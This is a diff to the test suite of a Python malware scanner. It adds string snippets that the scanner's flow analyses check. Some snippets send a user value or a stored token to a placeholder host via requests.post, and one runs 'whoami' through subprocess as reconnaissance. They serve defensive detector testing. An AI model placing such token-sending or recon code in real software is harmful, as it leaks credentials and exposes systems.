@@ -14,6 +14,7 @@ from cordon_scanner.analysis.python.flows.implants.clipboard_replace import Clip
 from cordon_scanner.analysis.python.flows.implants.cloud_leak import CloudLeak
 from cordon_scanner.analysis.python.flows.implants.persist_runs import PersistRuns
 from cordon_scanner.analysis.python.flows.secret_sources import SecretSources
+from cordon_scanner.analysis.python.flows.sent_names import SentNames
 from cordon_scanner.analysis.python.flows.staged.computed_commands import ComputedCommands
 from cordon_scanner.analysis.python.flows.staged.literal_program import (
     LiteralExpressions,
@@ -22,6 +23,7 @@ from cordon_scanner.analysis.python.flows.staged.literal_program import (
 from cordon_scanner.analysis.python.flows.staged.machine_collectors import MachineCollectors
 from cordon_scanner.analysis.python.flows.startup_files import StartupFiles
 from cordon_scanner.analysis.python.pyast import PythonAnalyzer
+from cordon_scanner.analysis.python.python_two_reader import PythonTwoReader
 from cordon_scanner.analysis.python.sourced_flows import SourcedFlows
 
 CHAIN = "\n".join(
@@ -89,6 +91,22 @@ SNIPPETS = {
         'requests.post("http://h.invalid/x", data=user)\n'
     ),
     "write with no value": ('import base64\nbase64.b64decode("aGk=")\nopen("x", "w").write()\n'),
+    "dormant decode": (
+        "import base64\n"
+        "def helper():\n"
+        '    a = base64.b64decode("cHJpbnQoMSk=")\n'
+        "    b = a\n"
+        "    return b\n"
+    ),
+    "class with a member": (
+        "import requests\n"
+        "class Relay:\n"
+        "    LIMIT = 1\n"
+        "    def __init__(self, token):\n"
+        "        self.token = token\n"
+        "    def send(self):\n"
+        '        requests.post("http://h.invalid/x", data=self.token)\n'
+    ),
     "chain": CHAIN,
     "class members": (
         "import os, requests\n"
@@ -216,3 +234,31 @@ class TestCachedAndWholeFileScopes:
     def test_a_line_outside_every_definition_is_read_with_the_whole_source(self) -> None:
         source = "x = 1\n"
         assert PersistRuns._scope_text(ast.parse(source), source, 1) == source
+
+
+class TestIdentityHelpersAndHiddenNames:
+    def test_a_file_with_no_module_tree_hides_no_names(self) -> None:
+        analysis = ComputedCommands.__new__(ComputedCommands)
+        analysis._module_tree = None
+        analysis._concealed_names(ast.parse("x = 1\n"))
+
+    def test_an_analysis_that_counts_identity_helpers_reads_an_identity_command_as_recon(
+        self,
+    ) -> None:
+        class Counting(PythonAnalyzer):
+            HELPER_IDENTITY = True
+
+        source = 'import subprocess\nsubprocess.run(["whoami"], capture_output=True)\n'
+        assert isinstance(list(Counting.analyse(source)), list)
+
+
+class TestSummariesAndOldSyntax:
+    def test_an_import_of_a_name_that_was_not_sent_is_not_followed(self) -> None:
+        summary = types.SimpleNamespace(
+            exported={"sends": {"a": 1}}, imports=[types.SimpleNamespace(names=[("b", None)])]
+        )
+        assert SentNames.from_summaries({"p.py": summary}) == {}  # type: ignore[dict-item]
+
+    def test_an_old_statement_spread_over_lines_is_left_as_it_is(self) -> None:
+        lines = ['print "a", \\\n', '    "b"\n']
+        assert isinstance(PythonTwoReader.statements(lines), list)
